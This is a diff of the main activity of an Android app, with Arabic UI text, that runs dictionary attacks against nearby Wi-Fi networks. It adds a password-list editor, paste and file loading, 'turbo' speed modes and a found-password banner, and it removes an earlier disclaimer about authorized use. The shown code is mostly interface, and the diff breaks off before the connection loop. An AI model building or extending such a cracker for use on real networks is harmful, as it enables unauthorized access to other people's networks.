@@ -9,11 +9,7 @@ import android.content.Intent;
 import android.content.IntentFilter;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
-import android.graphics.Canvas;
-import android.graphics.Paint;
-import android.graphics.RectF;
 import android.graphics.Typeface;
-import android.graphics.drawable.Drawable;
 import android.graphics.drawable.GradientDrawable;
 import android.net.ConnectivityManager;
 import android.net.Network;
@@ -30,25 +26,30 @@ import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.os.VibrationEffect;
+import android.os.Vibrator;
 import android.provider.OpenableColumns;
+import android.text.Editable;
 import android.text.TextUtils;
+import android.text.TextWatcher;
 import android.util.TypedValue;
 import android.view.Gravity;
 import android.view.View;
 import android.view.ViewGroup;
-import android.view.inputmethod.EditorInfo;
 import android.widget.EditText;
 import android.widget.FrameLayout;
 import android.widget.LinearLayout;
 import android.widget.ProgressBar;
 import android.widget.ScrollView;
 import android.widget.TextView;
+import android.widget.Toast;
 
 import java.io.BufferedReader;
 import java.io.InputStream;
 import java.io.InputStreamReader;
 import java.util.ArrayList;
 import java.util.Collections;
+import java.util.LinkedHashSet;
 import java.util.List;
 
 public class MainActivity extends android.app.Activity {
@@ -57,68 +58,74 @@ public class MainActivity extends android.app.Activity {
     private static final int FILE_PICK = 200;
 
     // ─── PALETTE ───────────────────────────────────────────────
-    private static final int BG        = 0xFF0D0D0D;
-    private static final int SURFACE   = 0xFF161616;
+    private static final int BG        = 0xFF0A0A0C;
+    private static final int SURFACE   = 0xFF141416;
     private static final int CARD      = 0xFF1C1C1E;
-    private static final int DIVIDER   = 0xFF2A2A2C;
-    private static final int TXT       = 0xFFE5E5E7;
-    private static final int TXT_SEC   = 0xFF8E8E93;
+    private static final int CARD_ALT  = 0xFF222224;
+    private static final int DIVIDER   = 0xFF2C2C2E;
+    private static final int TXT       = 0xFFE5E5EA;
+    private static final int TXT_DIM   = 0xFF8E8E93;
+    private static final int TXT_DARK  = 0xFF636366;
     private static final int ACCENT    = 0xFF0A84FF;
     private static final int GREEN     = 0xFF30D158;
     private static final int RED       = 0xFFFF453A;
     private static final int ORANGE    = 0xFFFF9F0A;
     private static final int CYAN      = 0xFF64D2FF;
+    private static final int PURPLE    = 0xFFBF5AF2;
 
     private WifiManager wifiManager;
     private ConnectivityManager connManager;
     private Handler handler = new Handler(Looper.getMainLooper());
 
     // tabs
-    private static final int TAB_SCAN = 0;
-    private static final int TAB_ATTACK = 1;
-    private static final int TAB_INFO = 2;
+    private static final int TAB_SCAN = 0, TAB_EDITOR = 1, TAB_ATTACK = 2;
     private int currentTab = TAB_SCAN;
 
-    // scan tab
-    private LinearLayout scanPage;
+    // pages
+    private LinearLayout scanPage, editorPage, attackPage;
+
+    // scan
     private LinearLayout networkListLayout;
     private TextView scanStatus;
 
-    // attack tab
-    private LinearLayout attackPage;
-    private TextView targetLabel;
-    private TextView timerLabel;
-    private TextView wlLabel;
+    // editor
+    private EditText editorField;
+    private TextView lineCountLabel;
+
+    // attack
+    private TextView targetLabel, timerLabel, speedLabel, progressText, ppsLabel;
     private ProgressBar progressBar;
-    private TextView progressText;
     private LinearLayout passwordListLayout;
     private ScrollView passwordScroll;
-    private View startBtn;
     private TextView startBtnLabel;
     private View resultBanner;
-    private TextView resultText;
+    private TextView resultText, resultPass;
 
-    // info tab
-    private LinearLayout infoPage;
-
-    // bottom nav
-    private View navScan, navAttack, navInfo;
-    private TextView navScanLabel, navAttackLabel, navInfoLabel;
-    private View navScanDot, navAttackDot, navInfoDot;
+    // nav
+    private TextView navScanLabel, navEditorLabel, navAttackLabel;
+    private View navScanDot, navEditorDot, navAttackDot;
 
     // state
     private String selectedSSID = null;
     private String selectedBSSID = null;
+    private String originalSSID = null;
     private List<String> wordlist = new ArrayList<>();
-    private String wlFileName = "";
-    private List<View> passwordRows = new ArrayList<>();
     private List<TextView> statusLabels = new ArrayList<>();
 
     private ConnectivityManager.NetworkCallback activeCallback = null;
     private volatile boolean running = false;
     private volatile boolean stopRequested = false;
+    private boolean legacyBlocked = false;
     private long startTime = 0;
     private int currentIndex = 0;
+    private List<String> foundPasswords = new ArrayList<>();
+
+    // speed: 0=normal, 1=fast, 2=turbo
+    private int speedMode = 2;
+    private static final int[] POLL_MS_MODES   = {400, 250, 150};
+    private static final int[] MAX_POLLS_MODES = {10,  7,   5};
+    private static final String[] SPEED_NAMES  = {"عادي", "سريع", "خارق"};
+    private static final int[] SPEED_COLORS    = {ACCENT, ORANGE, RED};
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
@@ -126,11 +133,19 @@ public class MainActivity extends android.app.Activity {
         wifiManager = (WifiManager) getApplicationContext().getSystemService(WIFI_SERVICE);
         connManager = (ConnectivityManager) getSystemService(CONNECTIVITY_SERVICE);
 
-        // status bar color
         if (Build.VERSION.SDK_INT >= 21) {
             getWindow().setStatusBarColor(BG);
             getWindow().setNavigationBarColor(SURFACE);
         }
+
+        // save original network
+        try {
+            android.net.wifi.WifiInfo wi = wifiManager.getConnectionInfo();
+            if (wi != null && wi.getSSID() != null) {
+                originalSSID = wi.getSSID().replace("\"", "");
+                if ("<unknown ssid>".equals(originalSSID)) originalSSID = null;
+            }
+        } catch (Exception ignored) {}
 
         setContentView(buildUI());
         requestPerms();
@@ -149,34 +164,28 @@ public class MainActivity extends android.app.Activity {
 
     @Override
     public void onRequestPermissionsResult(int r, String[] p, int[] g) {
-        if (r == PERM_REQ) {
-            boolean ok = true;
-            for (int v : g) if (v != PackageManager.PERMISSION_GRANTED) { ok = false; break; }
-            if (ok) startScan();
-        }
+        if (r == PERM_REQ) startScan();
     }
 
     // ═══════════════════════════════════════════════════════════
-    //  MAIN UI
+    //  ROOT UI
     // ═══════════════════════════════════════════════════════════
 
     private View buildUI() {
-        LinearLayout root = new LinearLayout(this);
-        root.setOrientation(LinearLayout.VERTICAL);
+        LinearLayout root = vStack();
         root.setBackgroundColor(BG);
 
         FrameLayout content = new FrameLayout(this);
-
         scanPage = buildScanPage();
+        editorPage = buildEditorPage();
         attackPage = buildAttackPage();
-        infoPage = buildInfoPage();
 
         content.addView(scanPage, frameFill());
+        content.addView(editorPage, frameFill());
         content.addView(attackPage, frameFill());
-        content.addView(infoPage, frameFill());
 
+        editorPage.setVisibility(View.GONE);
         attackPage.setVisibility(View.GONE);
-        infoPage.setVisibility(View.GONE);
 
         root.addView(content, new LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, 0, 1f));
@@ -191,39 +200,180 @@ public class MainActivity extends android.app.Activity {
 
     private LinearLayout buildScanPage() {
         LinearLayout page = vStack();
-        page.setBackgroundColor(BG);
 
-        // header
-        LinearLayout header = hStack();
-        header.setPadding(dp(20), dp(52), dp(20), dp(16));
+        LinearLayout hdr = hStack();
+        hdr.setPadding(dp(20), dp(48), dp(20), dp(14));
+        hdr.setGravity(Gravity.CENTER_VERTICAL);
 
-        TextView title = label("الشبكات", 24, TXT, true);
-        header.addView(title, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        TextView title = label("idk677", 22, TXT, true);
+        title.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        hdr.addView(title, new LinearLayout.LayoutParams(0, wrap(), 1f));
 
-        // scan button
-        TextView scanBtn = label("تحديث", 15, ACCENT, true);
-        scanBtn.setPadding(dp(16), dp(8), dp(16), dp(8));
-        scanBtn.setBackground(pill(0x1A0A84FF, dp(16)));
-        scanBtn.setOnClickListener(v -> startScan());
-        header.addView(scanBtn);
+        TextView refreshBtn = chipBtn("تحديث", ACCENT, 0x200A84FF);
+        refreshBtn.setOnClickListener(v -> startScan());
+        hdr.addView(refreshBtn);
 
-        page.addView(header, matchWrap());
+        page.addView(hdr, matchWrap());
 
-        // scan status
-        scanStatus = label("جاري البحث...", 13, TXT_SEC, false);
-        scanStatus.setPadding(dp(20), 0, dp(20), dp(8));
+        scanStatus = label("جاري البحث...", 12, TXT_DIM, false);
+        scanStatus.setPadding(dp(20), 0, dp(20), dp(6));
         page.addView(scanStatus, matchWrap());
 
-        // network list
+        page.addView(divider(), matchWrap());
+
         ScrollView scroll = new ScrollView(this);
         scroll.setClipToPadding(false);
         networkListLayout = vStack();
-        networkListLayout.setPadding(dp(16), 0, dp(16), dp(16));
+        networkListLayout.setPadding(dp(12), dp(8), dp(12), dp(80));
         scroll.addView(networkListLayout);
-        page.addView(scroll, new LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, 0, 1f));
+        page.addView(scroll, new LinearLayout.LayoutParams(match(), 0, 1f));
 
         return page;
+    }
+
+    // ═══════════════════════════════════════════════════════════
+    //  EDITOR PAGE
+    // ═══════════════════════════════════════════════════════════
+
+    private LinearLayout buildEditorPage() {
+        LinearLayout page = vStack();
+
+        LinearLayout hdr = hStack();
+        hdr.setPadding(dp(20), dp(48), dp(20), dp(10));
+        hdr.setGravity(Gravity.CENTER_VERTICAL);
+
+        TextView title = label("كلمات المرور", 20, TXT, true);
+        hdr.addView(title, new LinearLayout.LayoutParams(0, wrap(), 1f));
+
+        LinearLayout btns = hStack();
+        btns.setGravity(Gravity.CENTER_VERTICAL);
+
+        TextView fileBtn = chipBtn("ملف", ACCENT, 0x200A84FF);
+        fileBtn.setOnClickListener(v -> pickFile());
+        btns.addView(fileBtn);
+
+        TextView pasteBtn = chipBtn("لصق", CYAN, 0x2064D2FF);
+        LinearLayout.LayoutParams pbLp = wrapWrap(); pbLp.leftMargin = dp(6);
+        pasteBtn.setOnClickListener(v -> pasteFromClipboard());
+        btns.addView(pasteBtn, pbLp);
+
+        TextView clearBtn = chipBtn("حذف", RED, 0x20FF453A);
+        LinearLayout.LayoutParams cbLp = wrapWrap(); cbLp.leftMargin = dp(6);
+        clearBtn.setOnClickListener(v -> { editorField.setText(""); updateLineCount(); });
+        btns.addView(clearBtn, cbLp);
+
+        hdr.addView(btns);
+        page.addView(hdr, matchWrap());
+
+        lineCountLabel = label("0 سطر", 12, TXT_DIM, true);
+        lineCountLabel.setPadding(dp(20), 0, dp(20), dp(6));
+        lineCountLabel.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        page.addView(lineCountLabel, matchWrap());
+
+        page.addView(divider(), matchWrap());
+
+        editorField = new EditText(this);
+        editorField.setBackgroundColor(0x00000000);
+        editorField.setTextColor(TXT);
+        editorField.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
+        editorField.setTypeface(Typeface.MONOSPACE);
+        editorField.setHint("اكتب كل كلمة مرور في سطر...\n\nأو اضغط \"ملف\" لتحميل قائمة\nأو \"لصق\" للصق من الحافظة");
+        editorField.setHintTextColor(TXT_DARK);
+        editorField.setGravity(Gravity.TOP | Gravity.RIGHT);
+        editorField.setPadding(dp(16), dp(12), dp(16), dp(12));
+        editorField.setMinLines(10);
+        editorField.setInputType(android.text.InputType.TYPE_CLASS_TEXT
+                | android.text.InputType.TYPE_TEXT_FLAG_MULTI_LINE
+                | android.text.InputType.TYPE_TEXT_FLAG_NO_SUGGESTIONS);
+        editorField.setVerticalScrollBarEnabled(true);
+        editorField.addTextChangedListener(new TextWatcher() {
+            public void beforeTextChanged(CharSequence s, int a, int b, int c) {}
+            public void onTextChanged(CharSequence s, int a, int b, int c) {}
+            public void afterTextChanged(Editable e) { updateLineCount(); }
+        });
+
+        ScrollView edScroll = new ScrollView(this);
+        edScroll.addView(editorField, new ScrollView.LayoutParams(match(), wrap()));
+        page.addView(edScroll, new LinearLayout.LayoutParams(match(), 0, 1f));
+
+        // bottom action bar
+        LinearLayout actionBar = hStack();
+        actionBar.setBackgroundColor(SURFACE);
+        actionBar.setPadding(dp(16), dp(10), dp(16), dp(10));
+        actionBar.setGravity(Gravity.CENTER_VERTICAL);
+
+        TextView readyLabel = label("جاهز للفحص", 14, TXT_DIM, false);
+        actionBar.addView(readyLabel, new LinearLayout.LayoutParams(0, wrap(), 1f));
+
+        TextView goBtn = label("فحص", 15, 0xFF000000, true);
+        goBtn.setGravity(Gravity.CENTER);
+        goBtn.setPadding(dp(28), dp(10), dp(28), dp(10));
+        goBtn.setBackground(pill(GREEN, dp(20)));
+        goBtn.setOnClickListener(v -> {
+            loadEditorToWordlist();
+            if (wordlist.isEmpty()) {
+                Toast.makeText(this, "لا توجد كلمات مرور", Toast.LENGTH_SHORT).show();
+                return;
+            }
+            if (selectedSSID == null) {
+                Toast.makeText(this, "اختر شبكة أولا", Toast.LENGTH_SHORT).show();
+                switchTab(TAB_SCAN);
+                return;
+            }
+            switchTab(TAB_ATTACK);
+            buildPasswordList();
+        });
+        actionBar.addView(goBtn);
+
+        page.addView(actionBar, matchWrap());
+        return page;
+    }
+
+    private void updateLineCount() {
+        String text = editorField.getText().toString().trim();
+        if (text.isEmpty()) {
+            lineCountLabel.setText("0 سطر");
+            lineCountLabel.setTextColor(TXT_DIM);
+            return;
+        }
+        int count = 0;
+        for (String line : text.split("\\n")) {
+            if (!line.trim().isEmpty()) count++;
+        }
+        lineCountLabel.setText(count + " سطر");
+        lineCountLabel.setTextColor(count > 0 ? ACCENT : TXT_DIM);
+    }
+
+    private void pasteFromClipboard() {
+        ClipboardManager clip = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+        if (clip == null || !clip.hasPrimaryClip()) {
+            Toast.makeText(this, "الحافظة فارغة", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        ClipData cd = clip.getPrimaryClip();
+        if (cd == null || cd.getItemCount() == 0) return;
+        CharSequence text = cd.getItemAt(0).getText();
+        if (text == null || text.length() == 0) {
+            Toast.makeText(this, "الحافظة فارغة", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        String current = editorField.getText().toString();
+        if (!current.trim().isEmpty() && !current.endsWith("\n")) current += "\n";
+        editorField.setText(current + text.toString());
+        editorField.setSelection(editorField.getText().length());
+        updateLineCount();
+        Toast.makeText(this, "تم اللصق", Toast.LENGTH_SHORT).show();
+    }
+
+    private void loadEditorToWordlist() {
+        wordlist.clear();
+        String text = editorField.getText().toString();
+        LinkedHashSet<String> unique = new LinkedHashSet<>();
+        for (String line : text.split("\\n")) {
+            line = line.trim();
+            if (!line.isEmpty()) unique.add(line);
+        }
+        wordlist.addAll(unique);
     }
 
     // ═══════════════════════════════════════════════════════════
@@ -232,504 +382,195 @@ public class MainActivity extends android.app.Activity {
 
     private LinearLayout buildAttackPage() {
         LinearLayout page = vStack();
-        page.setBackgroundColor(BG);
 
-        // header
-        LinearLayout header = hStack();
-        header.setPadding(dp(20), dp(52), dp(20), dp(16));
+        LinearLayout hdr = hStack();
+        hdr.setPadding(dp(20), dp(48), dp(20), dp(10));
+        hdr.setGravity(Gravity.CENTER_VERTICAL);
 
-        TextView title = label("الفحص", 24, TXT, true);
-        header.addView(title, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        TextView title = label("الفحص", 20, TXT, true);
+        hdr.addView(title, new LinearLayout.LayoutParams(0, wrap(), 1f));
 
-        // start/stop button
         startBtnLabel = label("ابدأ", 15, 0xFF000000, true);
         startBtnLabel.setGravity(Gravity.CENTER);
-        startBtnLabel.setPadding(dp(24), dp(10), dp(24), dp(10));
-        startBtnLabel.setBackground(pill(ACCENT, dp(20)));
+        startBtnLabel.setPadding(dp(28), dp(10), dp(28), dp(10));
+        startBtnLabel.setBackground(pill(GREEN, dp(20)));
         startBtnLabel.setOnClickListener(v -> onStartStop());
-        startBtn = startBtnLabel;
-        header.addView(startBtnLabel);
+        hdr.addView(startBtnLabel);
 
-        page.addView(header, matchWrap());
+        page.addView(hdr, matchWrap());
 
-        // ── target card ──
-        LinearLayout targetCard = vStack();
-        targetCard.setBackground(roundRect(CARD, dp(14)));
-        targetCard.setPadding(dp(16), dp(14), dp(16), dp(14));
+        // target card
+        LinearLayout targetCard = hStack();
+        targetCard.setBackground(roundRect(CARD, dp(12)));
+        targetCard.setPadding(dp(14), dp(12), dp(14), dp(12));
+        targetCard.setGravity(Gravity.CENTER_VERTICAL);
         LinearLayout.LayoutParams tcLp = matchWrap();
         tcLp.leftMargin = dp(16); tcLp.rightMargin = dp(16);
         page.addView(targetCard, tcLp);
 
-        TextView targetHint = label("الهدف", 11, TXT_SEC, true);
-        targetCard.addView(targetHint, matchWrap());
+        TextView wifiIcon = label("((.))", 13, ACCENT, true);
+        wifiIcon.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        LinearLayout.LayoutParams wiLp = wrapWrap(); wiLp.rightMargin = dp(10);
+        targetCard.addView(wifiIcon, wiLp);
 
-        targetLabel = label("لم يتم الاختيار", 17, TXT, true);
-        LinearLayout.LayoutParams tlLp = matchWrap();
-        tlLp.topMargin = dp(2);
-        targetCard.addView(targetLabel, tlLp);
+        LinearLayout targetCol = vStack();
+        TextView targetHint = label("الهدف", 10, TXT_DIM, true);
+        targetCol.addView(targetHint, matchWrap());
+        targetLabel = label("اختر شبكة", 16, TXT, true);
+        targetCol.addView(targetLabel, matchWrap());
+        targetCard.addView(targetCol, new LinearLayout.LayoutParams(0, wrap(), 1f));
 
-        // ── timer + progress row ──
+        TextView changeBtn = chipBtn("تغيير", TXT_DIM, 0x15FFFFFF);
+        changeBtn.setOnClickListener(v -> { if (!running) switchTab(TAB_SCAN); });
+        targetCard.addView(changeBtn);
+
+        // speed selector
+        LinearLayout speedRow = hStack();
+        speedRow.setGravity(Gravity.CENTER_VERTICAL);
+        speedRow.setPadding(dp(16), dp(12), dp(16), dp(4));
+
+        TextView speedTitle = label("السرعة:", 13, TXT_DIM, true);
+        speedRow.addView(speedTitle, wrapWrap());
+
+        for (int i = 0; i < 3; i++) {
+            final int mode = i;
+            TextView btn = label(SPEED_NAMES[i], 12, mode == speedMode ? 0xFF000000 : SPEED_COLORS[i], true);
+            btn.setPadding(dp(14), dp(6), dp(14), dp(6));
+            btn.setBackground(pill(mode == speedMode ? SPEED_COLORS[i] : (SPEED_COLORS[i] & 0x20FFFFFF), dp(12)));
+            btn.setGravity(Gravity.CENTER);
+            LinearLayout.LayoutParams bLp = wrapWrap(); bLp.leftMargin = dp(6);
+            btn.setOnClickListener(v -> { if (!running) { speedMode = mode; rebuildSpeedRow(speedRow); } });
+            btn.setTag("speed_" + i);
+            speedRow.addView(btn, bLp);
+        }
+
+        View spacer = new View(this);
+        speedRow.addView(spacer, new LinearLayout.LayoutParams(0, 1, 1f));
+
+        speedLabel = label(SPEED_NAMES[speedMode], 12, SPEED_COLORS[speedMode], true);
+        speedLabel.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        speedRow.addView(speedLabel);
+
+        page.addView(speedRow, matchWrap());
+
+        // stats
         LinearLayout statRow = hStack();
+        statRow.setPadding(dp(16), dp(8), dp(16), dp(4));
         statRow.setGravity(Gravity.CENTER_VERTICAL);
-        LinearLayout.LayoutParams srLp = matchWrap();
-        srLp.leftMargin = dp(16); srLp.rightMargin = dp(16); srLp.topMargin = dp(10);
-        page.addView(statRow, srLp);
 
-        timerLabel = label("0.0s", 14, TXT_SEC, true);
+        timerLabel = label("0.0s", 13, TXT_DIM, true);
         timerLabel.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
         statRow.addView(timerLabel);
 
-        View spacer = new View(this);
-        statRow.addView(spacer, new LinearLayout.LayoutParams(0, 1, 1f));
+        ppsLabel = label("", 11, PURPLE, true);
+        ppsLabel.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        LinearLayout.LayoutParams ppsLp = wrapWrap(); ppsLp.leftMargin = dp(10);
+        statRow.addView(ppsLabel, ppsLp);
 
-        progressText = label("0 / 0", 14, TXT_SEC, true);
+        View sp2 = new View(this);
+        statRow.addView(sp2, new LinearLayout.LayoutParams(0, 1, 1f));
+
+        progressText = label("0/0", 13, TXT_DIM, true);
         progressText.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
         statRow.addView(progressText);
 
-        // progress bar
+        page.addView(statRow, matchWrap());
+
         progressBar = new ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal);
         progressBar.setMax(100);
         progressBar.setProgress(0);
-        progressBar.setIndeterminate(false);
         LinearLayout.LayoutParams pbLp = matchWrap();
-        pbLp.topMargin = dp(8); pbLp.leftMargin = dp(16); pbLp.rightMargin = dp(16);
-        pbLp.height = dp(3);
+        pbLp.height = dp(2); pbLp.leftMargin = dp(16); pbLp.rightMargin = dp(16); pbLp.topMargin = dp(4);
         page.addView(progressBar, pbLp);
 
-        // ── wordlist row ──
-        LinearLayout wlRow = hStack();
-        wlRow.setGravity(Gravity.CENTER_VERTICAL);
-        wlRow.setPadding(dp(16), dp(10), dp(16), dp(4));
+        // result banner
+        LinearLayout bannerWrap = vStack();
+        bannerWrap.setPadding(dp(16), dp(8), dp(16), dp(4));
 
-        wlLabel = label("لا يوجد ملف", 14, TXT_SEC, false);
-        wlRow.addView(wlLabel, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        LinearLayout bannerCard = vStack();
+        bannerCard.setBackground(roundRect(GREEN, dp(12)));
+        bannerCard.setPadding(dp(16), dp(12), dp(16), dp(12));
+        bannerCard.setGravity(Gravity.CENTER);
 
-        // paste button
-        TextView pasteBtn = label("لصق", 13, CYAN, true);
-        pasteBtn.setPadding(dp(14), dp(6), dp(14), dp(6));
-        pasteBtn.setBackground(pill(0x1A64D2FF, dp(12)));
-        pasteBtn.setOnClickListener(v -> { if (!running) pasteWordlist(); });
-        LinearLayout.LayoutParams pbtnLp = wrapWrap();
-        pbtnLp.rightMargin = dp(8);
-        wlRow.addView(pasteBtn, pbtnLp);
-
-        // file button
-        TextView fileBtn = label("ملف", 13, ACCENT, true);
-        fileBtn.setPadding(dp(14), dp(6), dp(14), dp(6));
-        fileBtn.setBackground(pill(0x1A0A84FF, dp(12)));
-        fileBtn.setOnClickListener(v -> { if (!running) pickFile(); });
-        wlRow.addView(fileBtn, wrapWrap());
-
-        page.addView(wlRow, matchWrap());
-
-        // ── result banner (hidden) ──
-        resultText = label("", 15, 0xFF000000, true);
+        resultText = label("", 14, 0xFF000000, true);
         resultText.setGravity(Gravity.CENTER);
-        resultText.setPadding(dp(16), dp(10), dp(16), dp(10));
-        resultBanner = resultText;
-        LinearLayout.LayoutParams rbLp = matchWrap();
-        rbLp.leftMargin = dp(16); rbLp.rightMargin = dp(16); rbLp.topMargin = dp(8);
-        page.addView(resultBanner, rbLp);
+        bannerCard.addView(resultText, matchWrap());
+
+        resultPass = label("", 18, 0xFF000000, true);
+        resultPass.setGravity(Gravity.CENTER);
+        resultPass.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        resultPass.setOnClickListener(v -> {
+            String pw = resultPass.getText().toString().trim();
+            if (!pw.isEmpty()) {
+                ClipboardManager cm = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+                if (cm != null) { cm.setPrimaryClip(ClipData.newPlainText("pw", pw)); Toast.makeText(this, "تم النسخ", Toast.LENGTH_SHORT).show(); }
+            }
+        });
+        LinearLayout.LayoutParams rpLp = matchWrap(); rpLp.topMargin = dp(2);
+        bannerCard.addView(resultPass, rpLp);
+
+        bannerWrap.addView(bannerCard, matchWrap());
+        resultBanner = bannerWrap;
+        page.addView(resultBanner, matchWrap());
         resultBanner.setVisibility(View.GONE);
 
-        // ── password list ──
+        // password list
         passwordScroll = new ScrollView(this);
         passwordScroll.setClipToPadding(false);
-        LinearLayout.LayoutParams psLp = new LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, 0, 1f);
-        psLp.topMargin = dp(6);
-
         passwordListLayout = vStack();
-        passwordListLayout.setPadding(dp(12), dp(4), dp(12), dp(16));
+        passwordListLayout.setPadding(dp(4), dp(4), dp(4), dp(16));
         passwordScroll.addView(passwordListLayout);
-        page.addView(passwordScroll, psLp);
+        page.addView(passwordScroll, new LinearLayout.LayoutParams(match(), 0, 1f));
 
         return page;
     }
 
-    // ═══════════════════════════════════════════════════════════
-    //  INFO PAGE
-    // ═══════════════════════════════════════════════════════════
-
-    private LinearLayout buildInfoPage() {
-        LinearLayout page = vStack();
-        page.setBackgroundColor(BG);
-        page.setPadding(dp(24), dp(52), dp(24), dp(24));
-
-        TextView title = label("WiFi Chk", 28, TXT, true);
-        title.setGravity(Gravity.CENTER);
-        page.addView(title, matchWrap());
-
-        TextView ver = label("v2.0", 14, TXT_SEC, false);
-        ver.setGravity(Gravity.CENTER);
-        LinearLayout.LayoutParams vLp = matchWrap(); vLp.topMargin = dp(2);
-        page.addView(ver, vLp);
-
-        // divider
-        View div = new View(this);
-        div.setBackgroundColor(DIVIDER);
-        LinearLayout.LayoutParams dLp = matchWrap(); dLp.topMargin = dp(24); dLp.bottomMargin = dp(24); dLp.height = dp(1);
-        page.addView(div, dLp);
-
-        // steps card
-        LinearLayout card = vStack();
-        card.setBackground(roundRect(CARD, dp(14)));
-        card.setPadding(dp(18), dp(16), dp(18), dp(16));
-        page.addView(card, matchWrap());
-
-        String[] steps = {
-            "1.  افتح تاب \"الشبكات\" وامسح",
-            "2.  اختر الشبكة المستهدفة",
-            "3.  افتح تاب \"الفحص\"",
-            "4.  حمّل ملف كلمات مرور أو الصق",
-            "5.  اضغط \"ابدأ\" وانتظر",
-        };
-        for (int i = 0; i < steps.length; i++) {
-            TextView step = label(steps[i], 14, TXT, false);
-            step.setGravity(Gravity.RIGHT);
-            step.setLineSpacing(dp(4), 1f);
-            LinearLayout.LayoutParams sLp = matchWrap();
-            if (i > 0) sLp.topMargin = dp(6);
-            card.addView(step, sLp);
-        }
-
-        // disclaimer
-        TextView disc = label("تذكير: غير مسؤول عن سوء الاستخدام.\nاستخدمه فقط على شبكات مصرح لك باختبارها.", 12, TXT_SEC, false);
-        disc.setGravity(Gravity.CENTER);
-        disc.setLineSpacing(dp(3), 1f);
-        LinearLayout.LayoutParams dcLp = matchWrap(); dcLp.topMargin = dp(20);
-        page.addView(disc, dcLp);
-
-        // credit
-        TextView credit = label("@4.tyz", 13, ACCENT, true);
-        credit.setGravity(Gravity.CENTER);
-        LinearLayout.LayoutParams crLp = matchWrap(); crLp.topMargin = dp(16);
-        page.addView(credit, crLp);
-
-        return page;
-    }
-
-    // ═══════════════════════════════════════════════════════════
-    //  BOTTOM NAV
-    // ═══════════════════════════════════════════════════════════
-
-    private LinearLayout buildBottomNav() {
-        LinearLayout nav = hStack();
-        nav.setBackgroundColor(SURFACE);
-        nav.setGravity(Gravity.CENTER);
-        nav.setPadding(0, dp(6), 0, dp(10));
-
-        // top line
-        View line = new View(this);
-        line.setBackgroundColor(DIVIDER);
-
-        LinearLayout wrapper = vStack();
-        wrapper.addView(line, new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(1)));
-        wrapper.addView(nav, new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
-
-        // items
-        LinearLayout s = buildNavItem("الشبكات");
-        LinearLayout a = buildNavItem("الفحص");
-        LinearLayout i = buildNavItem("حول");
-
-        navScanLabel = (TextView) s.getChildAt(1);
-        navAttackLabel = (TextView) a.getChildAt(1);
-        navInfoLabel = (TextView) i.getChildAt(1);
-        navScanDot = s.getChildAt(0);
-        navAttackDot = a.getChildAt(0);
-        navInfoDot = i.getChildAt(0);
-
-        s.setOnClickListener(v -> switchTab(TAB_SCAN));
-        a.setOnClickListener(v -> switchTab(TAB_ATTACK));
-        i.setOnClickListener(v -> switchTab(TAB_INFO));
-
-        navScan = s; navAttack = a; navInfo = i;
-
-        nav.addView(s, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-        nav.addView(a, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-        nav.addView(i, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-
-        updateNavColors();
-        return wrapper;
-    }
-
-    private LinearLayout buildNavItem(String text) {
-        LinearLayout col = vStack();
-        col.setGravity(Gravity.CENTER_HORIZONTAL);
-        col.setPadding(0, dp(8), 0, dp(2));
-        col.setClickable(true);
-
-        // dot indicator
-        View dot = new View(this);
-        dot.setBackground(pill(ACCENT, dp(2)));
-        col.addView(dot, new LinearLayout.LayoutParams(dp(4), dp(4)));
-
-        TextView lbl = label(text, 12, TXT_SEC, true);
-        lbl.setGravity(Gravity.CENTER);
-        LinearLayout.LayoutParams lp = wrapWrap();
-        lp.topMargin = dp(4);
-        col.addView(lbl, lp);
-
-        return col;
-    }
-
-    private void switchTab(int tab) {
-        if (running && tab != TAB_ATTACK) return;
-        currentTab = tab;
-        scanPage.setVisibility(tab == TAB_SCAN ? View.VISIBLE : View.GONE);
-        attackPage.setVisibility(tab == TAB_ATTACK ? View.VISIBLE : View.GONE);
-        infoPage.setVisibility(tab == TAB_INFO ? View.VISIBLE : View.GONE);
-        updateNavColors();
-    }
-
-    private void updateNavColors() {
-        navScanLabel.setTextColor(currentTab == TAB_SCAN ? TXT : TXT_SEC);
-        navAttackLabel.setTextColor(currentTab == TAB_ATTACK ? TXT : TXT_SEC);
-        navInfoLabel.setTextColor(currentTab == TAB_INFO ? TXT : TXT_SEC);
-        navScanDot.setVisibility(currentTab == TAB_SCAN ? View.VISIBLE : View.INVISIBLE);
-        navAttackDot.setVisibility(currentTab == TAB_ATTACK ? View.VISIBLE : View.INVISIBLE);
-        navInfoDot.setVisibility(currentTab == TAB_INFO ? View.VISIBLE : View.INVISIBLE);
-    }
-
-    // ═══════════════════════════════════════════════════════════
-    //  SCAN
-    // ═══════════════════════════════════════════════════════════
-
-    private void startScan() {
-        if (!wifiManager.isWifiEnabled()) {
